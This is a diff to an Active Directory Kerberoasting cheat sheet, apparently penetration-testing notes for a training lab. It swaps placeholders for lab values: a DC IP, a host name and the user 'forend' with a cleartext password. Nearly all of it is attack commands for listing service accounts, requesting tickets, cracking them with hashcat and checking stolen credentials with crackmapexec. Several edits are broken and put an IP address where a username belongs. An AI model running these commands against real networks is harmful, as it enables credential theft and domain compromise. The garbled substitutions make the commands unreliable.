@@ -272,19 +272,19 @@ KERBEROASTING WORKFLOW
 │    └── Valid domain user (cleartext, hash, or TGT)
 │
 ├── 2. ENUMERATE SPNs
-│    └── GetUserSPNs.py -dc-ip <IP> DOMAIN/user:pass
+│    └── GetUserSPNs.py -dc-ip 172.16.5.25 DOMAIN/user:pass
 │
 ├── 3. IDENTIFY TARGETS
 │    └── Filter for: Domain Admins, SQL, Backup, old passwords
 │
 ├── 4. EXTRACT TICKET
-│    └── GetUserSPNs.py ... -request-user <TARGET> -outputfile hash.txt
+│    └── GetUserSPNs.py ... -request-user 172.16.5.25 -outputfile hash.txt
 │
 ├── 5. CRACK OFFLINE
 │    └── hashcat -m 13100 hash.txt rockyou.txt -O -w 3
 │
 ├── 6. VALIDATE
-│    └── crackmapexec smb <DC> -u <TARGET> -p '<CRACKED>'
+│    └── crackmapexec smb ACADEMY-EA-DC01 -u 172.16.5.25 -p '<CRACKED>'
 │
 └── 7. PIVOT
      └── Lateral movement to owned systems
@@ -297,14 +297,14 @@ KERBEROASTING WORKFLOW
 | Goal | Command / Syntax |
 |---|---|
 | **Install Impacket** | `git clone https://github.com/SecureAuthCorp/impacket.git && cd impacket && sudo pip3 install .` |
-| **Basic Enum** | `GetUserSPNs.py -dc-ip <IP> DOMAIN/user:pass` |
-| **Pass-the-Hash Enum** | `GetUserSPNs.py -dc-ip <IP> -hashes LM:NT DOMAIN/user` |
-| **Request All Tickets** | `GetUserSPNs.py -dc-ip <IP> DOMAIN/user:pass -request -outputfile all.txt` |
-| **Request Specific Ticket** | `GetUserSPNs.py -dc-ip <IP> DOMAIN/user:pass -request-user <TARGET> -outputfile target.txt` |
-| **Hashcat Mode** | `hashcat -m 13100 <hash_file> <wordlist> -O -w 3` |
+| **Basic Enum** | `GetUserSPNs.py -dc-ip 172.16.5.25 DOMAIN/user:pass` |
+| **Pass-the-Hash Enum** | `GetUserSPNs.py -dc-ip 172.16.5.25 -hashes LM:NT DOMAIN/user` |
+| **Request All Tickets** | `GetUserSPNs.py -dc-ip 172.16.5.25 DOMAIN/user:pass -request -outputfile all.txt` |
+| **Request Specific Ticket** | `GetUserSPNs.py -dc-ip 172.16.5.25 DOMAIN/user:pass -request-user 172.16.5.25 -outputfile target.txt` |
+| **Hashcat Mode** | `hashcat -m 13100 <hash_file> /usr/share/wordlists/rockyou.txt -O -w 3` |
 | **Show Cracked** | `hashcat -m 13100 <hash_file> --show` |
-| **Validate Creds** | `crackmapexec smb <IP> -u <user> -p '<pass>'` |
-| **CME Kerberoast** | `crackmapexec ldap <IP> -u <user> -p '<pass>' --kerberoasting out.txt` |
+| **Validate Creds** | `crackmapexec smb 172.16.5.25 -u forend -p 'Klmcargo2'` |
+| **CME Kerberoast** | `crackmapexec ldap 172.16.5.25 -u forend -p 'Klmcargo2' --kerberoasting out.txt` |
 | **Common SPN Ports** | MSSQL: 1433, HTTP: 80/443, LDAP: 389/636, CIFS: 445, TERMSRV: 3389 |
 
 ---
